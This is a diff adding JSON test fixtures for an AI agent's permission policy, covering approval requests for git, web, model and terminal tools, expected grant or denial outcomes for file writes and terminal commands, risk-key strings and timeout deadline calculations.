+    {
+      "state": {
+        "runId": "run_1",
+        "parentRunId": null,
+        "correlationId": "correlation_2",
+        "status": "running",
+        "startedAt": "2026-10-28T13:00:00.000Z",
+        "actor": {
+          "id": "fixture-user",
+          "kind": "local_user"
+        },
+        "workspace": {
+          "id": "workspace_fixture",
+          "rootRef": "local:/fixture",
+          "conversationId": "conversation_fixture"
+        },
+        "goal": "Do work",
+        "engine": null,
+        "permissionMode": "ask",
+        "permissionSnapshot": [],
+        "fullAccessAuthority": null,
+        "retryOfRunId": null,
+        "effectivePermissions": [],
+        "toolCalls": [
+          {
+            "toolCallId": "tool_policy",
+            "capabilityId": "git.log",
+            "providerId": "fixture",
+            "status": "requested",
+            "input": {
+              "relativePath": "src/../file.txt",
+              "command": "git status",
+              "cwd": "/fixture"
+            }
+          }
+        ],
+        "planProposals": [],
+        "evidence": [],
+        "claimWaivers": [],
+        "budget": {
+          "entries": [],
+          "exhausted": false,
+          "blockingReasons": []
+        },
+        "externalDiffDecisions": [],
+        "pendingUserQuestion": null,
+        "pendingApprovalIds": [],
+        "cancelRequested": false,
+        "finishedAt": null,
+        "failedReason": null,
+        "recovery": null,
+        "degradedEvents": []
+      },
+      "events": [],
+      "requirement": {
+        "scope": "git.read",
+        "defaultGrant": "auto"
+      },
+      "actions": [
+        {
+          "type": "request_approval",
+          "scope": "git.read",
+          "toolCallId": "tool_policy",
+          "capabilityId": "git.log",
+          "providerId": "fixture",
+          "grant": "auto",
+          "boundary": "run",
+          "reason": "git.log requires git.read"
+        }
+      ]
+    },
+    {
+      "state": {
+        "runId": "run_1",
+        "parentRunId": null,
+        "correlationId": "correlation_2",
+        "status": "running",
+        "startedAt": "2026-10-28T13:00:00.000Z",
+        "actor": {
+          "id": "fixture-user",
+          "kind": "local_user"
+        },
+        "workspace": {
+          "id": "workspace_fixture",
+          "rootRef": "local:/fixture",
+          "conversationId": "conversation_fixture"
+        },
+        "goal": "Do work",
+        "engine": null,
+        "permissionMode": "ask",
+        "permissionSnapshot": [],
+        "fullAccessAuthority": null,
+        "retryOfRunId": null,
+        "effectivePermissions": [],
+        "toolCalls": [
+          {
+            "toolCallId": "tool_policy",
+            "capabilityId": "model.invoke",
+            "providerId": "fixture",
+            "status": "requested",
+            "input": {
+              "relativePath": "src/../file.txt",
+              "command": "git status",
+              "cwd": "/fixture"
+            }
+          }
+        ],
+        "planProposals": [],
+        "evidence": [],
+        "claimWaivers": [],
+        "budget": {
+          "entries": [],
+          "exhausted": false,
+          "blockingReasons": []
+        },
+        "externalDiffDecisions": [],
+        "pendingUserQuestion": null,
+        "pendingApprovalIds": [],
+        "cancelRequested": false,
+        "finishedAt": null,
+        "failedReason": null,
+        "recovery": null,
+        "degradedEvents": []
+      },
+      "events": [],
+      "requirement": {
+        "scope": "model.invoke",
+        "defaultGrant": "auto"
+      },
+      "actions": [
+        {
+          "type": "request_approval",
+          "scope": "model.invoke",
+          "toolCallId": "tool_policy",
+          "capabilityId": "model.invoke",
+          "providerId": "fixture",
+          "grant": "auto",
+          "boundary": "run",
+          "reason": "model.invoke requires model.invoke"
+        }
+      ]
+    },
+    {
+      "state": {
+        "runId": "run_1",
+        "parentRunId": null,
+        "correlationId": "correlation_2",
+        "status": "running",
+        "startedAt": "2026-10-28T13:00:00.000Z",
+        "actor": {
+          "id": "fixture-user",
+          "kind": "local_user"
+        },
+        "workspace": {
+          "id": "workspace_fixture",
+          "rootRef": "local:/fixture",
+          "conversationId": "conversation_fixture"
+        },
+        "goal": "Do work",
+        "engine": null,
+        "permissionMode": "ask",
+        "permissionSnapshot": [],
+        "fullAccessAuthority": null,
+        "retryOfRunId": null,
+        "effectivePermissions": [],
+        "toolCalls": [
+          {
+            "toolCallId": "tool_policy",
+            "capabilityId": "planner.propose",
+            "providerId": "fixture",
+            "status": "requested",
+            "input": {
+              "relativePath": "src/../file.txt",
+              "command": "git status",
+              "cwd": "/fixture"
+            }
+          }
+        ],
+        "planProposals": [],
+        "evidence": [],
+        "claimWaivers": [],
+        "budget": {
+          "entries": [],
+          "exhausted": false,
+          "blockingReasons": []
+        },
+        "externalDiffDecisions": [],
+        "pendingUserQuestion": null,
+        "pendingApprovalIds": [],
+        "cancelRequested": false,
+        "finishedAt": null,
+        "failedReason": null,
+        "recovery": null,
+        "degradedEvents": []
+      },
+      "events": [],
+      "requirement": {
+        "scope": "model.invoke",
+        "defaultGrant": "auto"
+      },
+      "actions": [
+        {
+          "type": "request_approval",
+          "scope": "model.invoke",
+          "toolCallId": "tool_policy",
+          "capabilityId": "planner.propose",
+          "providerId": "fixture",
+          "grant": "auto",
+          "boundary": "run",
+          "reason": "planner.propose requires model.invoke"
+        }
+      ]
+    },
+    {
+      "state": {
+        "runId": "run_1",
+        "parentRunId": null,
+        "correlationId": "correlation_2",
+        "status": "running",
+        "startedAt": "2026-10-28T13:00:00.000Z",
+        "actor": {
+          "id": "fixture-user",
+          "kind": "local_user"
+        },
+        "workspace": {
+          "id": "workspace_fixture",
+          "rootRef": "local:/fixture",
+          "conversationId": "conversation_fixture"
+        },
+        "goal": "Do work",
+        "engine": null,
+        "permissionMode": "ask",
+        "permissionSnapshot": [],
+        "fullAccessAuthority": null,
+        "retryOfRunId": null,
+        "effectivePermissions": [],
+        "toolCalls": [
+          {
+            "toolCallId": "tool_policy",
+            "capabilityId": "web.fetch",
+            "providerId": "fixture",
+            "status": "requested",
+            "input": {
+              "relativePath": "src/../file.txt",
+              "command": "git status",
+              "cwd": "/fixture"
+            }
+          }
+        ],
+        "planProposals": [],
+        "evidence": [],
+        "claimWaivers": [],
+        "budget": {
+          "entries": [],
+          "exhausted": false,
+          "blockingReasons": []
+        },
+        "externalDiffDecisions": [],
+        "pendingUserQuestion": null,
+        "pendingApprovalIds": [],
+        "cancelRequested": false,
+        "finishedAt": null,
+        "failedReason": null,
+        "recovery": null,
+        "degradedEvents": []
+      },
+      "events": [],
+      "requirement": {
+        "scope": "network",
+        "defaultGrant": "auto"
+      },
+      "actions": [
+        {
+          "type": "request_approval",
+          "scope": "network",
+          "toolCallId": "tool_policy",
+          "capabilityId": "web.fetch",
+          "providerId": "fixture",
+          "grant": "auto",
+          "boundary": "run",
+          "reason": "web.fetch requires network"
+        }
+      ]
+    },
+    {
+      "state": {
+        "runId": "run_1",
+        "parentRunId": null,
+        "correlationId": "correlation_2",
+        "status": "running",
+        "startedAt": "2026-10-28T13:00:00.000Z",
+        "actor": {
+          "id": "fixture-user",
+          "kind": "local_user"
+        },
+        "workspace": {
+          "id": "workspace_fixture",
+          "rootRef": "local:/fixture",
+          "conversationId": "conversation_fixture"
+        },
+        "goal": "Do work",
+        "engine": null,
+        "permissionMode": "ask",
+        "permissionSnapshot": [],
+        "fullAccessAuthority": null,
+        "retryOfRunId": null,
+        "effectivePermissions": [],
+        "toolCalls": [
+          {
+            "toolCallId": "tool_policy",
+            "capabilityId": "web.search",
+            "providerId": "fixture",
+            "status": "requested",
+            "input": {
+              "relativePath": "src/../file.txt",
+              "command": "git status",
+              "cwd": "/fixture"
+            }
+          }
+        ],
+        "planProposals": [],
+        "evidence": [],
+        "claimWaivers": [],
+        "budget": {
+          "entries": [],
+          "exhausted": false,
+          "blockingReasons": []
+        },
+        "externalDiffDecisions": [],
+        "pendingUserQuestion": null,
+        "pendingApprovalIds": [],
+        "cancelRequested": false,
+        "finishedAt": null,
+        "failedReason": null,
+        "recovery": null,
+        "degradedEvents": []
+      },
+      "events": [],
+      "requirement": {
+        "scope": "network",
+        "defaultGrant": "auto"
+      },
+      "actions": [
+        {
+          "type": "request_approval",
+          "scope": "network",
+          "toolCallId": "tool_policy",
+          "capabilityId": "web.search",
+          "providerId": "fixture",
+          "grant": "auto",
+          "boundary": "run",
+          "reason": "web.search requires network"
+        }
+      ]
+    },
+    {
+      "state": {
+        "runId": "run_1",
+        "parentRunId": null,
+        "correlationId": "correlation_2",
+        "status": "running",
+        "startedAt": "2026-10-28T13:00:00.000Z",
+        "actor": {
+          "id": "fixture-user",
+          "kind": "local_user"
+        },
+        "workspace": {
+          "id": "workspace_fixture",
+          "rootRef": "local:/fixture",
+          "conversationId": "conversation_fixture"
+        },
+        "goal": "Do work",
+        "engine": null,
+        "permissionMode": "ask",
+        "permissionSnapshot": [],
+        "fullAccessAuthority": null,
+        "retryOfRunId": null,
+        "effectivePermissions": [],
+        "toolCalls": [
+          {
+            "toolCallId": "tool_policy",
+            "capabilityId": "external_agent.run",
+            "providerId": "fixture",
+            "status": "requested",
+            "input": {
+              "relativePath": "src/../file.txt",
+              "command": "git status",
+              "cwd": "/fixture"
+            }
+          }
+        ],
+        "planProposals": [],
+        "evidence": [],
+        "claimWaivers": [],
+        "budget": {
+          "entries": [],
+          "exhausted": false,
+          "blockingReasons": []
+        },
+        "externalDiffDecisions": [],
+        "pendingUserQuestion": null,
+        "pendingApprovalIds": [],
+        "cancelRequested": false,
+        "finishedAt": null,
+        "failedReason": null,
+        "recovery": null,
+        "degradedEvents": []
+      },
+      "events": [],
+      "requirement": {
+        "scope": "remote.execute",
+        "defaultGrant": "auto"
+      },
+      "actions": [
+        {
+          "type": "call_provider",
+          "capabilityId": "external_agent.run",
+          "providerId": "fixture",
+          "toolCallId": "tool_policy",
+          "input": {
+            "relativePath": "src/../file.txt",
+            "command": "git status",
+            "cwd": "/fixture"
+          }
+        }
+      ]
+    },
+    {
+      "state": {
+        "runId": "run_1",
+        "parentRunId": null,
+        "correlationId": "correlation_2",
+        "status": "running",
+        "startedAt": "2026-10-28T13:00:00.000Z",
+        "actor": {
+          "id": "fixture-user",
+          "kind": "local_user"
+        },
+        "workspace": {
+          "id": "workspace_fixture",
+          "rootRef": "local:/fixture",
+          "conversationId": "conversation_fixture"
+        },
+        "goal": "Do work",
+        "engine": null,
+        "permissionMode": "ask",
+        "permissionSnapshot": [],
+        "fullAccessAuthority": null,
+        "retryOfRunId": null,
+        "effectivePermissions": [],
+        "toolCalls": [
+          {
+            "toolCallId": "tool_policy",
+            "capabilityId": "unknown",
+            "providerId": "fixture",
+            "status": "requested",
+            "input": {
+              "relativePath": "src/../file.txt",
+              "command": "git status",
+              "cwd": "/fixture"
+            }
+          }
+        ],
+        "planProposals": [],
+        "evidence": [],
+        "claimWaivers": [],
+        "budget": {
+          "entries": [],
+          "exhausted": false,
+          "blockingReasons": []
+        },
+        "externalDiffDecisions": [],
+        "pendingUserQuestion": null,
+        "pendingApprovalIds": [],
+        "cancelRequested": false,
+        "finishedAt": null,
+        "failedReason": null,
+        "recovery": null,
+        "degradedEvents": []
+      },
+      "events": [],
+      "requirement": null,
+      "actions": []
+    }
+  ],
+  "risks": [
+    {
+      "input": {
+        "command": "Git Status",
+        "cwd": "/fixture",
+        "workspaceRoot": "/fixture"
+      },
+      "expected": "terminal:local:powershell:.:git:6b937bb322176d8e"
+    },
+    {
+      "input": {
+        "command": "echo 😀",
+        "cwd": "/fixture/sub/../src",
+        "workspaceRoot": "/fixture"
+      },
+      "expected": "terminal:local:powershell:src:echo:8c91a8f92de40a46"
+    },
+    {
+      "input": {
+        "command": " \"X:/Bin/Tool.EXE\" -A",
+        "cwd": "X:/elsewhere",
+        "workspaceRoot": "X:/fixture"
+      },
+      "expected": "terminal:local:powershell:outside-workspace:tool:458bf31a33fe2462"
+    },
+    {
+      "input": {
+        "command": "",
+        "shell": "",
+        "cwd": null
+      },
+      "expected": "terminal:local:powershell:workspace:empty:18a7beeeaa527e7e"
+    }
+  ],
+  "contexts": [
+    {
+      "state": {
+        "runId": "run_1",
+        "parentRunId": null,
+        "correlationId": "correlation_2",
+        "status": "running",
+        "startedAt": "2026-10-28T13:00:00.000Z",
+        "actor": {
+          "id": "fixture-user",
+          "kind": "local_user"
+        },
+        "workspace": {
+          "id": "workspace_fixture",
+          "rootRef": "local:/fixture",
+          "conversationId": "conversation_fixture"
+        },
+        "goal": "Do work",
+        "engine": null,
+        "permissionMode": "ask",
+        "permissionSnapshot": [],
+        "fullAccessAuthority": null,
+        "retryOfRunId": null,
+        "effectivePermissions": [],
+        "toolCalls": [],
+        "planProposals": [],
+        "evidence": [],
+        "claimWaivers": [],
+        "budget": {
+          "entries": [],
+          "exhausted": false,
+          "blockingReasons": []
+        },
+        "externalDiffDecisions": [],
+        "pendingUserQuestion": null,
+        "pendingApprovalIds": [],
+        "cancelRequested": false,
+        "finishedAt": null,
+        "failedReason": null,
+        "recovery": null,
+        "degradedEvents": []
+      },
+      "action": {
+        "type": "call_provider",
+        "toolCallId": "tool_policy",
+        "capabilityId": "fs.write_file",
+        "providerId": "fixture",
+        "input": {
+          "relativePath": "file.txt",
+          "command": "git status",
+          "cwd": "/fixture"
+        }
+      },
+      "events": [],
+      "expected": {
+        "actor": {
+          "id": "fixture-user",
+          "kind": "local_user"
+        },
+        "workspace": {
+          "id": "workspace_fixture",
+          "rootRef": "local:/fixture",
+          "conversationId": "conversation_fixture"
+        },
+        "runId": "run_1",
+        "correlationId": "correlation_2",
+        "parentRunId": null,
+        "permissionMode": "ask",
+        "permissionSnapshot": [],
+        "fullAccessAuthority": null,
+        "retryOfRunId": null,
+        "runtimeTruthMode": "durable",
+        "oneTimeGrants": []
+      },
+      "failure": {
+        "ok": false,
+        "error": {
+          "code": "fs_write_requires_approval",
+          "message": "fs.write requires a matching policy grant."
+        }
+      }
+    },
+    {
+      "state": {
+        "runId": "run_1",
+        "parentRunId": null,
+        "correlationId": "correlation_2",
+        "status": "running",
+        "startedAt": "2026-10-28T13:00:00.000Z",
+        "actor": {
+          "id": "fixture-user",
+          "kind": "local_user"
+        },
+        "workspace": {
+          "id": "workspace_fixture",
+          "rootRef": "local:/fixture",
+          "conversationId": "conversation_fixture"
+        },
+        "goal": "Do work",
+        "engine": null,
+        "permissionMode": "ask",
+        "permissionSnapshot": [
+          {
+            "scope": "fs.write",
+            "grant": "auto",
+            "boundary": "run"
+          }
+        ],
+        "fullAccessAuthority": null,
+        "retryOfRunId": null,
+        "effectivePermissions": [],
+        "toolCalls": [],
+        "planProposals": [],
+        "evidence": [],
+        "claimWaivers": [],
+        "budget": {
+          "entries": [],
+          "exhausted": false,
+          "blockingReasons": []
+        },
+        "externalDiffDecisions": [],
+        "pendingUserQuestion": null,
+        "pendingApprovalIds": [],
+        "cancelRequested": false,
+        "finishedAt": null,
+        "failedReason": null,
+        "recovery": null,
+        "degradedEvents": []
+      },
+      "action": {
+        "type": "call_provider",
+        "toolCallId": "tool_policy",
+        "capabilityId": "fs.write_file",
+        "providerId": "fixture",
+        "input": {
+          "relativePath": "file.txt",
+          "command": "git status",
+          "cwd": "/fixture"
+        }
+      },
+      "events": [],
+      "expected": {
+        "actor": {
+          "id": "fixture-user",
+          "kind": "local_user"
+        },
+        "workspace": {
+          "id": "workspace_fixture",
+          "rootRef": "local:/fixture",
+          "conversationId": "conversation_fixture"
+        },
+        "runId": "run_1",
+        "correlationId": "correlation_2",
+        "parentRunId": null,
+        "permissionMode": "ask",
+        "permissionSnapshot": [
+          {
+            "scope": "fs.write",
+            "grant": "auto",
+            "boundary": "run"
+          }
+        ],
+        "fullAccessAuthority": null,
+        "retryOfRunId": null,
+        "runtimeTruthMode": "durable",
+        "oneTimeGrants": [
+          {
+            "key": {
+              "toolId": "fs.write",
+              "riskKey": "write_file:file.txt",
+              "workspaceHash": "w_dabe22dc",
+              "actorId": "fixture-user",
+              "boundary": "workspace"
+            },
+            "decision": "allow",
+            "source": "policy",
+            "reason": "Trusted run permission snapshot allows a diff-gated workspace write proposal."
+          }
+        ]
+      },
+      "failure": null
+    },
+    {
+      "state": {
+        "runId": "run_1",
+        "parentRunId": null,
+        "correlationId": "correlation_2",
+        "status": "running",
+        "startedAt": "2026-10-28T13:00:00.000Z",
+        "actor": {
+          "id": "fixture-user",
+          "kind": "local_user"
+        },
+        "workspace": {
+          "id": "workspace_fixture",
+          "rootRef": "local:/fixture",
+          "conversationId": "conversation_fixture"
+        },
+        "goal": "Do work",
+        "engine": null,
+        "permissionMode": "ask",
+        "permissionSnapshot": [],
+        "fullAccessAuthority": null,
+        "retryOfRunId": null,
+        "effectivePermissions": [],
+        "toolCalls": [],
+        "planProposals": [],
+        "evidence": [],
+        "claimWaivers": [],
+        "budget": {
+          "entries": [],
+          "exhausted": false,
+          "blockingReasons": []
+        },
+        "externalDiffDecisions": [],
+        "pendingUserQuestion": null,
+        "pendingApprovalIds": [],
+        "cancelRequested": false,
+        "finishedAt": null,
+        "failedReason": null,
+        "recovery": null,
+        "degradedEvents": []
+      },
+      "action": {
+        "type": "call_provider",
+        "toolCallId": "tool_policy",
+        "capabilityId": "terminal.exec",
+        "providerId": "fixture",
+        "input": {
+          "relativePath": "file.txt",
+          "command": "git status",
+          "cwd": "/fixture"
+        }
+      },
+      "events": [],
+      "expected": {
+        "actor": {
+          "id": "fixture-user",
+          "kind": "local_user"
+        },
+        "workspace": {
+          "id": "workspace_fixture",
+          "rootRef": "local:/fixture",
+          "conversationId": "conversation_fixture"
+        },
+        "runId": "run_1",
+        "correlationId": "correlation_2",
+        "parentRunId": null,
+        "permissionMode": "ask",
+        "permissionSnapshot": [],
+        "fullAccessAuthority": null,
+        "retryOfRunId": null,
+        "runtimeTruthMode": "durable",
+        "oneTimeGrants": []
+      },
+      "failure": {
+        "ok": false,
+        "error": {
+          "code": "terminal_command_requires_approval",
+          "message": "terminal.exec requires a matching policy grant."
+        }
+      }
+    },
+    {
+      "state": {
+        "runId": "run_1",
+        "parentRunId": null,
+        "correlationId": "correlation_2",
+        "status": "running",
+        "startedAt": "2026-10-28T13:00:00.000Z",
+        "actor": {
+          "id": "fixture-user",
+          "kind": "local_user"
+        },
+        "workspace": {
+          "id": "workspace_fixture",
+          "rootRef": "local:/fixture",
+          "conversationId": "conversation_fixture"
+        },
+        "goal": "Do work",
+        "engine": null,
+        "permissionMode": "ask",
+        "permissionSnapshot": [
+          {
+            "scope": "terminal.exec",
+            "grant": "auto",
+            "boundary": "run"
+          }
+        ],
+        "fullAccessAuthority": null,
+        "retryOfRunId": null,
+        "effectivePermissions": [],
+        "toolCalls": [],
+        "planProposals": [],
+        "evidence": [],
+        "claimWaivers": [],
+        "budget": {
+          "entries": [],
+          "exhausted": false,
+          "blockingReasons": []
+        },
+        "externalDiffDecisions": [],
+        "pendingUserQuestion": null,
+        "pendingApprovalIds": [],
+        "cancelRequested": false,
+        "finishedAt": null,
+        "failedReason": null,
+        "recovery": null,
+        "degradedEvents": []
+      },
+      "action": {
+        "type": "call_provider",
+        "toolCallId": "tool_policy",
+        "capabilityId": "terminal.exec",
+        "providerId": "fixture",
+        "input": {
+          "relativePath": "file.txt",
+          "command": "git status",
+          "cwd": "/fixture"
+        }
+      },
+      "events": [],
+      "expected": {
+        "actor": {
+          "id": "fixture-user",
+          "kind": "local_user"
+        },
+        "workspace": {
+          "id": "workspace_fixture",
+          "rootRef": "local:/fixture",
+          "conversationId": "conversation_fixture"
+        },
+        "runId": "run_1",
+        "correlationId": "correlation_2",
+        "parentRunId": null,
+        "permissionMode": "ask",
+        "permissionSnapshot": [
+          {
+            "scope": "terminal.exec",
+            "grant": "auto",
+            "boundary": "run"
+          }
+        ],
+        "fullAccessAuthority": null,
+        "retryOfRunId": null,
+        "runtimeTruthMode": "durable",
+        "oneTimeGrants": [
+          {
+            "key": {
+              "toolId": "terminal.exec",
+              "riskKey": "terminal:local:powershell:.:git:6b937bb322176d8e",
+              "workspaceHash": "w_dabe22dc",
+              "actorId": "fixture-user",
+              "boundary": "run"
+            },
+            "decision": "allow",
+            "source": "policy",
+            "reason": "Trusted run permission snapshot allows this exact terminal command with safety gates."
+          }
+        ]
+      },
+      "failure": null
+    },
+    {
+      "state": {
+        "runId": "run_1",
+        "parentRunId": null,
+        "correlationId": "correlation_2",
+        "status": "running",
+        "startedAt": "2026-10-28T13:00:00.000Z",
+        "actor": {
+          "id": "fixture-user",
+          "kind": "local_user"
+        },
+        "workspace": {
+          "id": "workspace_fixture",
+          "rootRef": "local:/fixture",
+          "conversationId": "conversation_fixture"
+        },
+        "goal": "Do work",
+        "engine": null,
+        "permissionMode": "ask",
+        "permissionSnapshot": [],
+        "fullAccessAuthority": null,
+        "retryOfRunId": null,
+        "effectivePermissions": [],
+        "toolCalls": [],
+        "planProposals": [],
+        "evidence": [],
+        "claimWaivers": [],
+        "budget": {
+          "entries": [],
+          "exhausted": false,
+          "blockingReasons": []
+        },
+        "externalDiffDecisions": [],
+        "pendingUserQuestion": null,
+        "pendingApprovalIds": [],
+        "cancelRequested": false,
+        "finishedAt": null,
+        "failedReason": null,
+        "recovery": null,
+        "degradedEvents": []
+      },
+      "action": {
+        "type": "call_provider",
+        "toolCallId": "tool_policy",
+        "capabilityId": "external_agent.run",
+        "providerId": "fixture",
+        "input": {
+          "relativePath": "file.txt",
+          "command": "git status",
+          "cwd": "/fixture"
+        }
+      },
+      "events": [],
+      "expected": {
+        "actor": {
+          "id": "fixture-user",
+          "kind": "local_user"
+        },
+        "workspace": {
+          "id": "workspace_fixture",
+          "rootRef": "local:/fixture",
+          "conversationId": "conversation_fixture"
+        },
+        "runId": "run_1",
+        "correlationId": "correlation_2",
+        "parentRunId": null
+      },
+      "failure": null
+    },
+    {
+      "state": {
+        "runId": "run_1",
+        "parentRunId": null,
+        "correlationId": "correlation_2",
+        "status": "running",
+        "startedAt": "2026-10-28T13:00:00.000Z",
+        "actor": {
+          "id": "fixture-user",
+          "kind": "local_user"
+        },
+        "workspace": {
+          "id": "workspace_fixture",
+          "rootRef": "local:/fixture",
+          "conversationId": "conversation_fixture"
+        },
+        "goal": "Do work",
+        "engine": null,
+        "permissionMode": "ask",
+        "permissionSnapshot": [
+          {
+            "scope": "fs.write",
+            "grant": "auto",
+            "boundary": "run"
+          }
+        ],
+        "fullAccessAuthority": null,
+        "retryOfRunId": null,
+        "effectivePermissions": [],
+        "toolCalls": [],
+        "planProposals": [],
+        "evidence": [],
+        "claimWaivers": [],
+        "budget": {
+          "entries": [],
+          "exhausted": false,
+          "blockingReasons": []
+        },
+        "externalDiffDecisions": [],
+        "pendingUserQuestion": null,
+        "pendingApprovalIds": [],
+        "cancelRequested": false,
+        "finishedAt": null,
+        "failedReason": null,
+        "recovery": null,
+        "degradedEvents": []
+      },
+      "action": {
+        "type": "call_provider",
+        "toolCallId": "tool_policy",
+        "capabilityId": "external_agent.run",
+        "providerId": "fixture",
+        "input": {
+          "relativePath": "file.txt",
+          "command": "git status",
+          "cwd": "/fixture"
+        }
+      },
+      "events": [],
+      "expected": {
+        "actor": {
+          "id": "fixture-user",
+          "kind": "local_user"
+        },
+        "workspace": {
+          "id": "workspace_fixture",
+          "rootRef": "local:/fixture",
+          "conversationId": "conversation_fixture"
+        },
+        "runId": "run_1",
+        "correlationId": "correlation_2",
+        "parentRunId": null
+      },
+      "failure": null
+    }
+  ],
+  "deadlines": [
+    {
+      "input": {
+        "toolInput": {},
+        "occurredAt": "2026-10-28T13:00:00.000Z"
+      },
+      "expected": null
+    },
+    {
+      "input": {
+        "toolInput": {
+          "timeoutMs": 1500
+        },
+        "occurredAt": "2026-10-28T13:00:00.000Z"
+      },
+      "expected": "2026-10-28T13:00:01.500Z"
+    },
+    {
+      "input": {
+        "toolInput": {
+          "requestTimeoutMs": 7
+        },
+        "explicitDeadlineAt": null,
+        "occurredAt": "2026-10-28T13:00:00.000Z"
+      },
+      "expected": null
+    },
+    {
+      "input": {
+        "toolInput": {
+          "timeoutMs": 0
+        },
+        "occurredAt": "2026-10-28T13:00:00.000Z"
+      },
+      "error": "codevalanche_agent_tool_operation_timeout_invalid"
+    },
+    {
+      "input": {
+        "toolInput": {
+          "timeoutMs": null,
+          "requestTimeoutMs": 5
+        },
+        "occurredAt": "2026-10-28T13:00:00.000Z"
+      },
+      "expected": "2026-10-28T13:00:00.005Z"
+    }
+  ]
+}
